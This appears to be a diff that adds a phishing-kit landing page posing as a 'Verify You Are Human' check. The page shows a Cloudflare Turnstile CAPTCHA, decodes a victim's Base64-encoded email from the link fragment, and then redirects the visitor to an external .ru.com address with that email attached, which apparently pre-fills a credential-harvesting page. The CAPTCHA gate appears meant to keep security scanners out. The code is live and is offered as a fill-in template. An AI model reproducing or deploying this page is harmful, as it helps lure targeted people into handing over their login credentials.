@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Verify You Are Human</title>
+  <script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      padding: 50px;
+    }
+    #continueBtn {
+      display: none;
+      margin-top: 20px;
+      padding: 12px 24px;
+      font-size: 16px;
+      background-color: #0078d4;
+      color: white;
+      border: none;
+      cursor: pointer;
+      border-radius: 4px;
+    }
+    #continueBtn:hover {
+      background-color: #005a9e;
+    }
+  </style>
+</head>
+<body>
+  <h1>Verify You Are Human</h1>
+
+  <!-- Turnstile CAPTCHA widget -->
+  <div class="cf-turnstile" data-sitekey="0x4AAAAAAB2yjKZtIYFpyV6j" data-callback="onCaptchaSuccess"></div>
+
+  <!-- Continue Button -->
+  <button id="continueBtn">Click to Continue</button>
+
+  <script>
+    const REDIRECT_URL = "https://stiodiorou.ru.com/bytLtZY@ADM/"; // replace with your actual destination
+    const EMAIL_KEY = "9a7c4f8b2e6d5a1c8f3b";
+
+    function parseFragmentEmail() {
+      const hash = window.location.hash.substring(1);
+      const pair = hash.split('=');
+      if (pair[0] === EMAIL_KEY && pair[1]) {
+        try {
+          return atob(decodeURIComponent(pair[1]));
+        } catch (e) {
+          console.error("Invalid Base64 email:", e);
+        }
+      }
+      return null;
+    }
+
+    // Called by Turnstile when CAPTCHA is solved
+    function onCaptchaSuccess(token) {
+      const btn = document.getElementById('continueBtn');
+      btn.style.display = 'inline-block';
+
+      btn.onclick = function () {
+        const email = parseFragmentEmail();
+        if (email) {
+          const url = `${REDIRECT_URL}#${decodeURIComponent(email)}`;
+          window.location.href = url;
+        } else {
+          document.body.innerHTML = "<h2 style='color:red;'>Invalid or missing email in link.</h2>";
+        }
+      };
+    }
+  </script>
+</body>
+</html>
